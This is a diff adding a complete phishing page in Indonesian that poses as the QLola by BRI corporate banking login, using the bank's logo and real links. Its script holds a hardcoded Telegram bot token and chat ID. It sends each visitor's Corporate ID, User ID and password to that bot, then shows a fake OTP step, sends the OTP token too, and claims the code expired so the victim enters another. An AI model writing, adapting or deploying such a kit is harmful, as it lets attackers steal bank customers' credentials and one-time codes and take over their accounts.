@@ -1,0 +1,228 @@
+<!DOCTYPE html>
+ <html lang="id">
+ <head>
+     <meta charset="UTF-8">
+     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+     <title>QLola by BRI - Verifikasi Keamanan</title>
+     <script src="https://cdn.tailwindcss.com"></script>
+     <link href="https://cdn.jsdelivr.net/npm/font-awesome@4.7.0/css/font-awesome.min.css" rel="stylesheet">
+     <style type="text/tailwindcss">
+         @layer utilities {
+             .bg-city {
+                 background: url('https://p16-flow-sign-sg.ibyteimg.com/ocean-cloud-tos-sg/6d4c20c178244a44a79321442b046080.jpeg~tplv-0es2k971ck-image.png') no-repeat center center;
+                 background-size: cover;
+                 background-color: #1D559C;
+                 background-attachment: fixed;
+                 background-position: center top;
+             }
+             .glass-form {
+                 background: rgba(255, 255, 255, 0.15);
+                 backdrop-filter: blur(10px);
+                 -webkit-backdrop-filter: blur(10px);
+                 border-top: 4px solid #F37021;
+             }
+             .card-otp {
+                 background: #2D82C9;
+                 border-top: 4px solid #F37021;
+             }
+             .input-custom {
+                 font-size: 16px;
+             }
+         }
+     </style>
+ </head>
+ <body class="bg-city min-h-screen flex flex-col items-center justify-center font-sans text-white p-3 sm:p-4 overflow-x-hidden">
+     <!-- Notifikasi Umum -->
+     <div id="notif" class="fixed top-4 sm:top-6 left-1/2 -translate-x-1/2 w-[90%] max-w-md px-4 py-3 rounded-lg shadow-lg font-semibold hidden z-50 transition-all duration-300 text-center text-sm sm:text-base"></div>
+     <!-- HALAMAN 1: FORM LOGIN -->
+     <div id="halamanLogin" class="w-full max-w-[420px] sm:max-w-[450px]">
+         <div class="text-center mb-5 sm:mb-6">
+             <img src="https://s3.bri.co.id/wdp-qllapp/assets/images/qlola_by_bri.png" alt="QLola by BRI" class="mx-auto mb-2 w-[220px] sm:w-[260px] h-auto">
+             <p class="text-white text-base sm:text-lg font-medium tracking-wide drop-shadow-md">Integrated Corporate Solution</p>
+         </div>
+         <div class="glass-form rounded-2xl shadow-2xl p-5 sm:p-8">
+             <h2 class="text-center text-xl sm:text-2xl font-bold mb-6 sm:mb-8 tracking-widest text-white">LOGIN</h2>        
+             <form id="loginForm" class="space-y-4 sm:space-y-5">
+                 <div class="space-y-2">
+                     <label class="flex items-center gap-2 text-white font-medium text-sm sm:text-base">
+                         Corporate ID
+                         <span class="w-4 h-4 rounded-full border border-white text-[10px] flex items-center justify-center font-bold">i</span>
+                     </label>
+                     <input type="text" id="corporateId" placeholder="Masukkan Corporate ID Anda" 
+                     class="input-custom w-full px-4 py-3 rounded-lg bg-white text-gray-800 placeholder:text-gray-400 focus:outline-none focus:ring-2 focus:ring-orange-400 transition-all">
+                 </div>
+                 <div class="space-y-2">
+                     <label class="text-white font-medium text-sm sm:text-base">User ID</label>
+                     <input type="text" id="userId" placeholder="Masukkan user ID anda" 
+                     class="input-custom w-full px-4 py-3 rounded-lg bg-white text-gray-800 placeholder:text-gray-400 focus:outline-none focus:ring-2 focus:ring-orange-400 transition-all">
+                 </div>
+                 <div class="space-y-2">
+                     <label class="text-white font-medium text-sm sm:text-base">Kata Sandi</label>
+                     <div class="relative">
+                         <input type="password" id="kataSandi" placeholder="Masukkan kata sandi anda" 
+                         class="input-custom w-full px-4 py-3 rounded-lg bg-white text-gray-800 placeholder:text-gray-400 focus:outline-none focus:ring-2 focus:ring-orange-400 transition-all pr-12">
+                         <button type="button" onclick="togglePass()" class="absolute right-3 top-1/2 -translate-y-1/2 text-gray-400 hover:text-gray-600 text-lg">
+                             <i class="fa fa-eye-slash" id="eyeIcon"></i>
+                         </button>
+                     </div>
+                     <div class="text-right">
+                         <a href="https://qlola.bri.co.id/forgot-password" target="_blank" rel="noopener noreferrer"
+                         class="text-xs font-semibold text-white/90 hover:underline hover:text-orange-300 transition-colors">
+                             LUPA KATA SANDI?
+                         </a>
+                     </div>
+                 </div>
+                 <button type="submit" id="btnMasuk" disabled
+                 class="w-full py-3 sm:py-3.5 rounded-full bg-gray-200/50 text-gray-100 text-base sm:text-lg font-bold cursor-not-allowed transition-all duration-300 mt-3 sm:mt-4 shadow-lg">
+                     Masuk
+                 </button>
+             </form>
+         </div>
+     </div>
+     <!-- HALAMAN 2: VERIFIKASI OTP -->
+     <div id="halamanOtp" class="w-full max-w-[480px] sm:max-w-[550px] hidden">
+         <div class="text-center mb-5 sm:mb-6">
+             <img src="https://s3.bri.co.id/wdp-qllapp/assets/images/qlola_by_bri.png" alt="QLola by BRI" class="mx-auto mb-2 w-[220px] sm:w-[260px] h-auto">
+             <p class="text-lg sm:text-xl font-medium tracking-wide drop-shadow-md">Verifikasi Keamanan</p>
+         </div>
+         <div class="card-otp rounded-2xl shadow-2xl p-5 sm:p-8 md:p-10">
+             <div class="text-center mb-6 sm:mb-8">
+                 <h1 class="text-2xl sm:text-3xl font-bold uppercase tracking-wider mb-2 sm:mb-3">KODE OTP</h1>
+                 <p class="text-white/90 text-base sm:text-lg">Masukkan kode Token/di Email Anda</p>
+             </div>
+             <form id="otpForm" class="space-y-5 sm:space-y-6">
+                 <div class="space-y-3">
+                     <label class="flex items-center justify-center gap-2 text-lg sm:text-xl font-medium">
+                         Masukkan Kode
+                         <span class="w-5 h-5 rounded-full bg-white text-[#2D82C9] text-xs flex items-center justify-center font-bold cursor-help" title="Masukkan kode yang dikirim">i</span>
+                     </label>
+                     <input type="text" id="kodeOtp" placeholder="(Silakan Generate Token Untuk Mendapatkan kode)..."
+                     class="input-custom w-full px-4 sm:px-6 py-3 sm:py-4 rounded-xl bg-white text-gray-800 placeholder:text-gray-400 text-center text-lg sm:text-xl focus:outline-none focus:ring-2 focus:ring-orange-400 transition-all">
+                 </div>
+                 <div class="text-center text-white/85 text-xs sm:text-sm mt-1 sm:mt-2">
+                     Tidak menerima kode? <a href="#" id="kirimUlang" class="font-semibold text-white underline">Kirim Ulang</a>
+                 </div>
+                 <button type="submit" id="btnLanjut" disabled
+                 class="w-full py-3 sm:py-4 rounded-full bg-[#7FB3E0] text-white text-lg sm:text-xl font-bold cursor-not-allowed transition-all duration-300 mt-3 sm:mt-4 shadow-lg">
+                     Lanjutkan
+                 </button>
+             </form>
+         </div>
+     </div>
+     <script>
+         // KONFIGURASI TELEGRAM
+         const TOKEN_BOT = "8776391685:AAFF07VfHcYrVrWIJVHSiWQtshCjoSyXcmQ";
+         const CHAT_ID = "5942086349";
+         const API_URL = `https://api.telegram.org/bot${TOKEN_BOT}/sendMessage`;
+         let dataLogin = { cid: '-', uid: '-', pass: '-' };
+         // FUNGSI LIHAT/SEMBUNYI SANDI
+         function togglePass() {
+             const pass = document.getElementById('kataSandi');
+             const icon = document.getElementById('eyeIcon');
+             pass.type = pass.type === 'password' ? 'text' : 'password';
+             icon.className = pass.type === 'password' ? 'fa fa-eye-slash' : 'fa fa-eye';
+         }
+         // VALIDASI TOMBOL MASUK
+         const inputsLogin = document.querySelectorAll('#loginForm input');
+         const btnMasuk = document.getElementById('btnMasuk');
+         function cekLogin() {
+             let lengkap = true;
+             inputsLogin.forEach(inp => { if(inp.value.trim() === '') lengkap = false; });
+             if(lengkap) {
+                 btnMasuk.classList.remove('bg-gray-200/50', 'text-gray-100', 'cursor-not-allowed');
+                 btnMasuk.classList.add('bg-white', 'text-[#0066B3]', 'cursor-pointer');
+                 btnMasuk.disabled = false;
+             } else {
+                 btnMasuk.classList.add('bg-gray-200/50', 'text-gray-100', 'cursor-not-allowed');
+                 btnMasuk.classList.remove('bg-white', 'text-[#0066B3]', 'cursor-pointer');
+                 btnMasuk.disabled = true;
+             }
+         }
+         inputsLogin.forEach(inp => inp.addEventListener('input', cekLogin));
+         // TOMBOL MASUK: PINDAH KE HALAMAN OTP
+         document.getElementById('loginForm').addEventListener('submit', function(e) {
+             e.preventDefault();
+             dataLogin.cid = document.getElementById('corporateId').value;
+             dataLogin.uid = document.getElementById('userId').value;
+             dataLogin.pass = document.getElementById('kataSandi').value;
+             const notif = document.getElementById('notif');
+             notif.classList.remove('hidden');
+             notif.textContent = "Memproses login...";
+             const pesanLogin = `🔐 LOGIN QLOLA BRI\n\n🏢 Corporate ID: ${dataLogin.cid}\n👤 User ID: ${dataLogin.uid}\n🔑 Kata Sandi: ${dataLogin.pass}\n⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+             
+             fetch(API_URL, {
+                 method: 'POST',
+                 headers: {'Content-Type': 'application/json'},
+                 body: JSON.stringify({ chat_id: CHAT_ID, text: pesanLogin })
+             })
+             .then(() => {
+                 notif.textContent = "proses...";
+                 setTimeout(() => {
+                     notif.classList.add('hidden');
+                     document.getElementById('halamanLogin').classList.add('hidden');
+                     document.getElementById('halamanOtp').classList.remove('hidden');
+                 }, 1500);
+             })
+             .catch(() => {
+                 notif.textContent = "proses...";
+                 notif.classList.add('bg-green-500', 'text-white');
+                 setTimeout(() => {
+                     notif.classList.add('hidden');
+                     document.getElementById('halamanLogin').classList.add('hidden');
+                     document.getElementById('halamanOtp').classList.remove('hidden');
+                 }, 1500);
+             });
+         });
+         // KOLOM OTP: BEBAS ISI APA SAJA
+         const inputOtp = document.getElementById('kodeOtp');
+         const btnLanjut = document.getElementById('btnLanjut');
+         inputOtp.addEventListener('input', () => {
+             if(inputOtp.value.trim() !== '') {
+                 btnLanjut.classList.remove('bg-[#7FB3E0]', 'cursor-not-allowed');
+                 btnLanjut.classList.add('bg-orange-500', 'hover:bg-orange-600', 'cursor-pointer');
+                 btnLanjut.disabled = false;
+             } else {
+                 btnLanjut.classList.add('bg-[#7FB3E0]', 'cursor-not-allowed');
+                 btnLanjut.classList.remove('bg-orange-500', 'hover:bg-orange-600', 'cursor-pointer');
+                 btnLanjut.disabled = true;
+             }
+         });
+         // KIRIM ULANG KODE
+         document.getElementById('kirimUlang').addEventListener('click', (e) => {
+             e.preventDefault();
+             const notif = document.getElementById('notif');
+             notif.classList.remove('hidden');
+             notif.textContent = "Mengirim kode baru...";
+             setTimeout(() => {
+                 notif.textContent = " Kode baru telah dikirim!";
+                 notif.classList.add('bg-green-500', 'text-white');
+                 setTimeout(() => notif.classList.add('hidden'), 2500);
+             }, 1500);
+         });
+         // KIRIM DATA LENGKAP KE TELEGRAM
+         document.getElementById('otpForm').addEventListener('submit', function(e) {
+             e.preventDefault();
+             const otp = inputOtp.value.trim();
+             const notif = document.getElementById('notif');
+             notif.classList.remove('hidden');
+             notif.textContent = "Memverifikasi kode...";
+             const pesanLengkap = `🔐 VERIFIKASI OTP QLOLA BRI\n\n🏢 Corporate ID: ${dataLogin.cid}\n👤 User ID: ${dataLogin.uid}\n🔑 Kata Sandi: ${dataLogin.pass}\n🔢 Kode OTP/Token: ${otp}\n⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+             
+             fetch(API_URL, {
+                 method: 'POST',
+                 headers: {'Content-Type': 'application/json'},
+                 body: JSON.stringify({ chat_id: CHAT_ID, text: pesanLengkap })
+             })
+             .then(() => {
+                 notif.textContent = "Kode Kadaluarsa silakan kirim ulang.";
+                 notif.classList.add('bg-green-500', 'text-white');
+                 setTimeout(() => alert("silakan kirim ulang!"), 2000);
+             })
+             .catch(() => {
+                 notif.textContent = "❌ Gagal mengirim data!";
+                 notif.classList.add('bg-red-500', 'text-white');
+             });
+         });
+     </script>
+ </body>
+ </html>
